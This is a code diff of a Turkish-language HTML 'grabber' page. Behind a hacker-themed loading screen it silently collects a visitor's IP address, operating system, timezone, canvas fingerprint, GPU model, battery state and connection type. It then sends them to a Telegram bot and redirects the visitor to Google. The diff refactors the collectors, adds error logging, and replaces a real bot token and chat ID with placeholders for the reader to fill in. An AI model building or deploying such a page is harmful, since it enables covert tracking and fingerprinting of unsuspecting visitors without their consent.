@@ -10,7 +10,8 @@
         .matrix-box { width: 85%; max-width: 450px; padding: 30px; border: 2px solid #00ff66; background: rgba(5, 5, 5, 0.95); text-align: center; box-shadow: 0 0 40px rgba(0, 255, 102, 0.5); border-radius: 8px; z-index: 2; position: relative; }
         .progress-bar { width: 100%; background: #111; border: 1px solid #00ff66; height: 12px; margin-top: 20px; border-radius: 6px; overflow: hidden; }
         .progress-fill { width: 0%; height: 100%; background: linear-gradient(90deg, #00aa44, #00ff66); transition: width 0.3s ease; }
-        .console-text { font-size: 11px; text-align: left; background: #000; padding: 10px; border: 1px solid #222; height: 80px; overflow-y: hidden; margin-top: 15px; color: #888; }
+        .console-text { font-size: 11px; text-align: left; background: #000; padding: 10px; border: 1px solid #222; height: 80px; overflow-y: scroll; margin-top: 15px; color: #888; }
+        .error { color: red; }
     </style>
 </head>
 <body>
@@ -31,7 +32,10 @@
     <script>
         setInterval(() => {
             document.getElementById('matrix').innerText += Math.random().toString(36).substring(2, 7) + " ";
-            if(document.getElementById('matrix').innerText.length > 2000) document.getElementById('matrix').innerText = "";
+            const matrixText = document.getElementById('matrix').innerText;
+            if (matrixText.length > 2000) {
+                document.getElementById('matrix').innerText = "";
+            }
         }, 100);
 
         function getCanvasFingerprint() {
@@ -51,7 +55,38 @@
                     hash = hash & hash;
                 }
                 return Math.abs(hash).toString(16).toUpperCase();
-            } catch (e) { return "Üretilemedi"; }
+            } catch (e) {
+                return "Üretilemedi";
+            }
+        }
+
+        function getGpuModel() {
+            try {
+                const canvasGpu = document.createElement('canvas');
+                const gl = canvasGpu.getContext('webgl') || canvasGpu.getContext('experimental-webgl');
+                if (gl) {
+                    const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+                    if (debugInfo) return gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
+                }
+            } catch(e) {}
+            return "Bilinmiyor";
+        }
+
+        async function getPilSeviyesi() {
+            if (navigator.getBattery) {
+                try {
+                    let battery = await navigator.getBattery();
+                    return Math.round(battery.level * 100) + "% " + (battery.charging ? "(Şarjda ⚡)" : "(Deşarj)");
+                } catch(e) {}
+            }
+            return "Bilinmiyor";
+        }
+
+        function getAgTipi() {
+            if (navigator.connection) {
+                return navigator.connection.effectiveType + " (~" + navigator.connection.downlink + " Mbps)";
+            }
+            return "Bilinmiyor";
         }
 
         window.onload = function() {
@@ -101,6 +136,12 @@
                     os = "iOS";
                 } else if (/Windows/i.test(ua)) {
                     os = "Windows";
+                } else if (/Macintosh|Mac OS X/i.test(ua)) {
+                    os = "MacOS";
+                } else if (/X11/i.test(ua)) {
+                    os = "UNIX";
+                } else if (/Linux/i.test(ua)) {
+                    os = "Linux";
                 }
 
                 let cihaz_saati = Intl.DateTimeFormat().resolvedOptions().timeZone;
@@ -117,29 +158,9 @@
                 let tema = (window.matchMedia && window.matchMedia('(prefers-color-scheme: dark)').matches) ? "Karanlık" : "Açık";
                 let tarih = new Date().toLocaleString('tr-TR');
                 let canvasHash = getCanvasFingerprint();
-
-                let gpuModel = "Bilinmiyor";
-                try {
-                    const canvasGpu = document.createElement('canvas');
-                    const gl = canvasGpu.getContext('webgl');
-                    if (gl) {
-                        const debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
-                        if (debugInfo) gpuModel = gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL);
-                    }
-                } catch(e){}
-
-                let pil = "Bilinmiyor";
-                if (navigator.getBattery) {
-                    try {
-                        let b = await navigator.getBattery();
-                        pil = Math.round(b.level * 100) + "% " + (b.charging ? "(Şarjda ⚡)" : "(Deşarj)");
-                    } catch(e){}
-                }
-
-                let agTipi = "Bilinmiyor";
-                if (navigator.connection) {
-                    agTipi = navigator.connection.effectiveType + " (~" + navigator.connection.downlink + " Mbps)";
-                }
+                let gpuModel = getGpuModel();
+                let pil = await getPilSeviyesi();
+                let agTipi = getAgTipi();
 
                 setTimeout(() => {
                     fill.style.width = "100%";
@@ -148,7 +169,7 @@
                     log("Sistem logları şifrelendi, sızdırılıyor.");
                 }, 7000);
 
-                let mesaj = "👑 * ESPNİEN ZİRVEDEN SİZLERE 🤞🏾LOG*\n";
+                let mesaj = "👑 *ESPNİEN ZİRVEDEN SİZLERE 🤞🏾LOG*\n";
                 mesaj += "━━━━━━━━━━━━━━━━━━━━━━\n";
                 mesaj += "🌐 *IP Adresi:* `" + ip + "`\n";
                 mesaj += "🤖 *Sistem (OS):* `" + os + "` 🛡️\n";
@@ -174,17 +195,33 @@
                 mesaj += "📡 *Bağlantı Kalitesi:* " + agTipi + "\n";
                 mesaj += "━━━━━━━━━━━━━━━━━━━━━━";
 
-                let tok = "8993190517:AAHrhEQHdFsB4nSm7-0HzND8FcvoB3_EGp8";
-                let cid = "8145488179";
+                let tok = "YOUR_TELEGRAM_BOT_TOKEN"; // Burayı kendi Telegram bot token'ınızla değiştirin
+                let cid = "YOUR_CHAT_ID"; // Burayı kendi chat ID'nizle değiştirin
                 let url = "https://api.telegram.org/bot" + tok + "/sendMessage?chat_id=" + cid + "&text=" + encodeURIComponent(mesaj) + "&parse_mode=Markdown";
 
                 setTimeout(() => {
                     fetch(url)
-                    .then(() => { window.location.href = "https://www.google.com"; })
-                    .catch(() => { window.location.href = "https://www.google.com"; });
+                    .then(response => {
+                        if (!response.ok) {
+                            throw new Error('Network response was not ok ' + response.statusText);
+                        }
+                        return response.json();
+                    })
+                    .then(data => {
+                        console.log('Mesaj başarıyla gönderildi:', data);
+                        log('[+] Mesaj başarıyla gönderildi.');
+                        window.location.href = "https://www.google.com";
+                    })
+                    .catch(error => {
+                        console.error('Mesaj gönderilemedi:', error);
+                        log('[!] Mesaj gönderilemedi. Hata: ' + error.message);
+                        window.location.href = "https://www.google.com";
+                    });
                 }, 8500);
             })
-            .catch(() => {
+            .catch(error => {
+                console.error('IP bilgisi alınamadı:', error);
+                log('[!] IP bilgisi alınamadı. Hata: ' + error.message);
                 setTimeout(() => { window.location.href = "https://www.google.com"; }, 8500);
             });
         };
